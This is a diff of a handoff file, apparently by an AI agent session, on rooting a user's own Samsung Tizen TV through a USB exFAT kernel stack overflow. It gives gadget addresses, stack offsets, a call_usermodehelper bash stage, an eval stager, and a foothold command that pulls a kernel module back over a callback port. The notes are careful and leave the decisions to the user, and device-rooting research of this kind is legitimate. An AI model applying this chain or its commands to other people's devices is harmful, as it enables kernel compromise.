@@ -13,16 +13,22 @@ on anything from that file without checking it against §3.**
 ## 0. The one-paragraph summary
 
 Root on this TV: **not yet. The USB image is built and verified two independent
-ways; one figure has to be read off this TV's `exfat_fs.ko` before the run.**
-The repo's own write-up (`USB-EXPLOIT.md`) has a complete chain for this exact
-kernel image, and every address in it is correct. The first session retired
-that chain after "correcting" its addresses by 0x40 and deciding its key gadget
-was "data, not code". Both were mistakes: a file offset was given an address
-0x40 above the real one. The image is in `../build/nikem-usb.img` (§2.6), it
-passes `lab-exfat/verify_trigger.py` (72/72) and upstream's simulator
-reproduces the write-up's recorded output line for line. Still open: the
-`ip = uniname + 1420` figure comes from upstream's lab, which ran a different
-pair of modules (§5.1). **Nothing has been written to the stick.**
+ways, and every figure in the chain is now derived from this TV's own
+bytes.** The repo's own write-up (`USB-EXPLOIT.md`) has a complete chain for
+this exact kernel image, and every address in it is correct. The first
+session retired that chain after "correcting" its addresses by 0x40 and
+deciding its key gadget was "data, not code". Both were mistakes: a file
+offset was given an address 0x40 above the real one. The image is in
+`../build/nikem-usb.img` (§2.6), it passes `lab-exfat/verify_trigger.py`
+(72/72) and upstream's simulator reproduces the write-up's recorded output
+line for line. `ip = uniname + 1420` is confirmed from `exfat_fs.ko` (§2.5).
+
+**Open before the run: the documented chain overruns the kernel stack.** A
+1980-byte overflow ends 272 bytes past the top of the scanning thread's
+8 KB kernel stack, in memory that is not the thread's own (§5.1). The
+write-up's one run on an identical TV survived it. A variant that stays
+inside the stack is possible but is not built (§6.1). **Nothing has been
+written to the stick.**
 
 Debloat: **measured 2026-12-16, six minutes after a reboot, none of it
 survived.** No boot hook, no masks, ACR and the other telemetry services
@@ -37,7 +43,7 @@ running (§2.1). The apps that were installed are still installed.
 | TV | Samsung **QN65Q70TAFXZC**, 10.0.0.60, platform `20_NIKEM_QTV`, Canada |
 | Firmware | `T-NKMAKUC-2743.0`, Tizen 6.0, Linux 4.1.10, ARMv7 |
 | Host | 10.0.0.72 (this machine); the TV's Developer Mode points at it |
-| sdb | `sdb connect 10.0.0.60:26101`. **Gives about two injections after each TV boot, then refuses** until the TV is power-cycled; host-side restarts alone do not reliably clear it (§8) |
+| sdb | `sdb connect 10.0.0.60:26101`. Injections come in a small budget that refills with time (§9) |
 | Shell | `tools/foreshell.py --tv 10.0.0.60 --callback-port 38000 '<cmd>' <secs>` as `uid 901` |
 | USB stick | Lexar, ~8.0 GB, serial `AAZA479EWIPW7QPS`, label `TVROOT`, empty. **Plugged into the host now**, mounted at `/media/jchowdhary/TVROOT` (plus a 1 MB `UEFI_NTFS` partition; the image overwrites the partition table). Writing it needs `sudo`: the user is not in the `disk` group |
 | Firewall | `allow from 10.0.0.60 to any port 38000 proto tcp` (confirmed by the user). The image's beacon uses this port so no new rule is needed |
@@ -89,8 +95,11 @@ the kernel and void the work in this repo.
 ```
 backups/artifacts/uImage-2743.bin   7,041,280 B  sha256 72b2673e1e7b…6453
 backups/artifacts/exfat_core.ko        65,198 B  sha256 9905f0dd05de…3d48
+backups/artifacts/exfat_fs.ko          29,566 B  sha256 ecba9abb4124…cff42   (pulled 2026-12-16)
 backups/artifacts/toc.bin               3,984 B
 ```
+
+`exfat_fs.ko`'s source on the TV is `/lib/modules/4.1.10/kernel/exfat_fs.ko`.
 
 The image's banner has the same builder host, compiler and build stamp as the
 `/proc/version` the first session recorded from the TV (`#1 SMP PREEMPT Thu
@@ -129,8 +138,11 @@ Upstream's `nikem` profile (`upstream-tvroot/tools/build_cave_blob.py`) and
 unit is stored and ends its element; a full element gets a NUL at the slot end.
 Saved `r4` is at `uniname + 520` … saved `pc` at `+556`. On the path the
 trigger takes, `ip = r7 + 0x310` is a live pointer into the overflow, which is
-the base the `ldm ip` gadget reads its frame from. Detail, the success-path
-gate and the clobbers to design around: `lab-exfat/ADDRESSES-FXZC.md` §3–§4.
+the base the `ldm ip` gadget reads its frame from. `exfat_iterate` (in
+`exfat_fs.ko`) passes `de = sp + 40`, which puts `ip` at `uniname + 1420`
+exactly. Detail, the success-path gate, the clobbers to design around, and
+how far the overflow reaches relative to the end of the kernel stack:
+`lab-exfat/ADDRESSES-FXZC.md` §3–§4.
 
 ### 2.6 The image
 
@@ -209,7 +221,8 @@ on what.
 |---|---|
 | Overflow; `ffsReadDir` returns with attacker `r4`–`sl`, `fp`, `sp`, `pc` | Frame and slot offsets verified from `exfat_core.ko`; replayed on the built image |
 | Success-path gate (name length and hash recomputed by the driver must match the stream entry) | Verified from the module: first 255 units, `calc_checksum_2byte`; the image passes (`ADDRESSES-FXZC.md` §4) |
-| `pc = 0xc05455bc`: `ldm ip,{…}`, `ip = uniname+1420` | Gadget verified. `ip = r7+0x310` verified from the module. **1420 is the write-up's, not re-derived** |
+| `pc = 0xc05455bc`: `ldm ip,{…}`, `ip = uniname+1420` | Gadget verified. `ip = uniname+1420` derived from this TV's `exfat_core.ko` and `exfat_fs.ko` |
+| Room on the stack for a 1980-byte overflow | **Negative by 272 bytes on the `getdents` path** (`stack_margin.py`) |
 | `r3 = memcpy`, `r4 = 0x21c`, `r6 = 0xc00083d8`, `fp = 0xc0008428` | Replayed from the image |
 | Copy window, saver, flush wrapper, stage-0: every frame read back from the cave after a replayed `memcpy` | Verified (`verify_trigger.py`) |
 | Stage: `call_usermodehelper("/bin/bash", {"bash","-c",cmd,NULL}, NULL, 0)`, then park | Disassembled; literals equal the export table. NULL `envp` is fine on this kernel: its `count()` returns 0 for NULL (`0xc0103b64`) |
@@ -220,16 +233,21 @@ on what.
 
 ## 5. What is not verified — the risks
 
-1. **`ip = uniname + 1420` is the one number not derived from this TV.** It
-   needs `exfat_readdir`'s `dir_entry_t` at `fp+548`, which is decided by
-   `exfat_fs.ko`. Upstream measured `fp+0x35c` in its lab on a different
-   module pair; the transfer to this one rests on the write-up's run. One
-   pull settles it (§6.1). If it is wrong, the `ldm` reads a wrong frame and
-   the kernel oopses in the scanner thread: recoverable by removing the stick.
-2. **Nothing has run on this TV.** The overflow writes 1980 bytes on a kernel
-   stack and the name conversion up to 765 more after the `dir_entry_t`
-   (ending 19 bytes short of the frame, if 1420 is right). The reference TV
-   survived it with the same software.
+1. **The documented chain overruns the kernel stack by 272 bytes.** With
+   `num_ext = 67` the overflow ends at `uniname + 1980`. From the frames in
+   `exfat_fs.ko` and the kernel image, the top of the scanning thread's 8 KB
+   kernel stack is at `uniname + 1708` on the `getdents` path. The last 272
+   bytes (the tail of the stage and 20 bytes of name pattern) land in
+   whatever memory follows that stack, which is not the thread's own and
+   can differ per boot. The stage's `argv` array sits beyond the top too.
+   `panic_on_oops` is 0 on this TV (live value), so a crash in a thread
+   kills the thread rather than rebooting; corruption of *another* task's
+   data is what it does not protect against. The write-up's one run on an
+   identical TV survived this. The documented boot loop (`num_ext = 70`)
+   overran by 362. `lab-exfat/stack_margin.py`, `ADDRESSES-FXZC.md` §3.
+2. **Nothing has run on this TV.** The overflow writes 1980 bytes on and
+   past a kernel stack; the name conversion writes up to 765 more after the
+   `dir_entry_t`, ending 19 bytes short of the frame.
 3. **`num_ext = 70` boot-looped the reference TV.** The builder freezes 67.
    Recovery from a hang: remove the stick, power-cycle.
 4. The beacon must be listening before the TV enumerates the stick, or the
@@ -246,21 +264,24 @@ on what.
 
 ## 6. Next steps, in order
 
-### 6.1 Confirm 1420 (needs a TV power cycle)
+### 6.1 Before the run: the user's decision on the overrun
 
-The foothold answers for about two operations after a boot. First operation:
+Two ways to go, both ending in the same first boot with the stick in:
 
-```
-python3 tools/foreshell.py --tv 10.0.0.60 --callback-port 38000 \
-  'sha256sum /lib/modules/4.1.10/kernel/exfat_fs.ko; echo B64BEGIN; base64 /lib/modules/4.1.10/kernel/exfat_fs.ko; echo B64END' 75
-```
+**(a) The image as built.** The documented, once-validated chain, with the
+272-byte overrun in §5.1.
 
-Then, with `lab-exfat/komodule.py`, read the caller of `FsReadDir`
-(`exfat_readdir`/`exfat_iterate`): the `dir_entry_t` must be at `sp + 512` at
-the call (`fp_ffs + 548 = uniname + 636`), so that `ip = r7 + 0x310 =
-uniname + 1420`. If it is elsewhere, stop: the injection offset and the
-builder's `1420` both change, and the name-conversion margin (§5.2) must be
-recomputed.
+**(b) A variant that stays inside the stack.** Feasible, not built. The
+payload may be at most 108 bytes (`num_ext = 57`, 1680 bytes written, ending
+28 bytes below the stack top), so the stage's command shrinks to about 26
+characters and only has to evaluate a script staged beforehand:
+`eval "$(cat /opt/media/x)"`. `/opt/media` and `/var/tmp` are writable by the
+foothold and on persistent storage (`/tmp` is tmpfs, wiped at boot);
+`/bin/sh` is bash and the kernel image holds the string `"/bin/sh"` at
+`0xc058c094`. What `x` then does has no length limit. Costs: a new stage
+(nobody's has ever run), `num_ext` 57 instead of the field-validated 67, one
+file left on `/opt`. Gains: no write into memory that is not the thread's
+own, so the worst case is an oops that kills the scanning thread.
 
 ### 6.2 The run (the user's go, and their hands)
 
@@ -307,6 +328,7 @@ HANDOFF.md                          this file
 lab-exfat/ADDRESSES-FXZC.md         the evidence: mapping, table, cave, frame, gate, withdrawals
 lab-exfat/selfcheck.py              asserts it all on raw bytes; stdlib; exits 0
 lab-exfat/verify_trigger.py         verifies a built image: 72 checks; independent of the builder
+lab-exfat/stack_margin.py           how far a 1980-byte overflow reaches past the kernel stack
 lab-exfat/kernelimage.py            the ONLY way to touch the kernel image (mapping, encoders)
 lab-exfat/mapping_test.py           mapping + §4 table; --symbol <name> looks up exports
 lab-exfat/komodule.py               exfat_core.ko by symbol, relocations resolved
@@ -337,10 +359,13 @@ backups/artifacts/                  uImage-2743.bin, exfat_core.ko, toc.bin
 * **Foothold:** `sdb` stays connected and `sdb shell "0 applist"` keeps
   answering while injections are refused with `SDB injection exited 1:
   closed`. What was observed 2026-12-16: after a TV boot the first two
-  injections worked; the third and everything after were refused; a daemon
-  restart after a 45 s settle did not recover it. From the host a refusal is
-  indistinguishable from a blocked callback. Plan TV work as two operations
-  per boot, most important first.
+  injections worked and the third was refused; daemon restarts with a short
+  or 45 s settle did not recover it; **after 35 minutes without any attempt
+  it worked again** (three more operations over the next ~15 minutes, then
+  fine again on later tries). So: it is not strictly per boot, it is a
+  budget that refills with time. From the host a refusal is
+  indistinguishable from a blocked callback. Space TV operations out, most
+  important first.
 * `foreshell.py --recover` re-injects after "closed" on the assumption that a
   closed session proves the command never ran. That is the first session's
   inference and is **not established**. Only use it with idempotent commands.
@@ -356,3 +381,7 @@ backups/artifacts/                  uImage-2743.bin, exfat_core.ko, toc.bin
   DUID; scrub before any push to the upstream author's repository.
 * The first session's `p2` payload (dropbear, keys) is not in the repo; if
   dropbear is wanted, it has to be rebuilt.
+* **Two stray files on the TV**, left 2026-12-16 by a write test of this
+  session: `/opt/share/.tvw` and `/opt/usr/share/.tvw` (empty, hidden). The
+  foothold user can create files there but cannot unlink them. Harmless;
+  `rm` them from the root shell.
